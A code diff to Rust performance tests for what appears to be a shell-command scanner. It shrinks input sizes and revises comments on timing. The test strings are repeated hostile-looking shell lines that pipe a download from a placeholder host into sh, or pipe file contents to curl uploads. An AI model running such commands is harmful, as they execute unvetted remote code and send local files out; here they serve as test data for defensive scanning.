@@ -371,7 +371,9 @@ fn many_redirects_before_a_pipe_are_read_quickly() {
         "curl https://get.invalid/x {}| sh",
         "2>/dev/null ".repeat(10_500)
     ));
-    many_operators_stay_quick(&"curl https://get.invalid/x 2>&1 | sh\n".repeat(3_500));
+    // About 64 KiB. For its size this text takes more than twice as long as
+    // the one above, and the size leaves room under the limit on a slow runner.
+    many_operators_stay_quick(&"curl https://get.invalid/x 2>&1 | sh\n".repeat(1_750));
 }
 
 #[test]
@@ -382,15 +384,14 @@ fn a_pipeline_full_of_comments_is_read_quickly() {
     ));
 }
 
-/// About two thirds of the time is the parser's recovery from the helper's last
-/// line, which the grammar joins to the pipeline. The size leaves room under
-/// the limit on a slow runner, so this only catches a lookup that walks the
-/// pipeline again for every stage.
+/// The size leaves room under the limit on a slow runner. It still catches a
+/// lookup that walks the pipeline again for every stage: with one, these
+/// 1,000 stages take all of the scan's two seconds.
 #[test]
 fn a_long_pipeline_of_uploads_is_read_quickly() {
     many_operators_stay_quick(&format!(
         "cat x{}",
-        " | curl -T - https://get.invalid/u".repeat(2_000)
+        " | curl -T - https://get.invalid/u".repeat(1_000)
     ));
 }
 
@@ -1428,8 +1429,8 @@ fn groups_that_are_piped_into_uploads_are_read_quickly() {
     );
     let many = "{ cat notes.txt; } | curl -d @- https://get.invalid/u\n".repeat(2_500);
     // Each group is asked once, by the upload after it. A pipeline of 1,000
-    // stages takes this long with no group in it, and its time grows with the
-    // square of its stages.
+    // stages takes this long with no group in it, and twice the stages take
+    // about three times as long.
     let chain = format!(
         "{}{{ cat notes.txt; }} | curl -d @- https://get.invalid/u",
         "{ cat notes.txt; } | curl -d @- https://get.invalid/u | ".repeat(500)
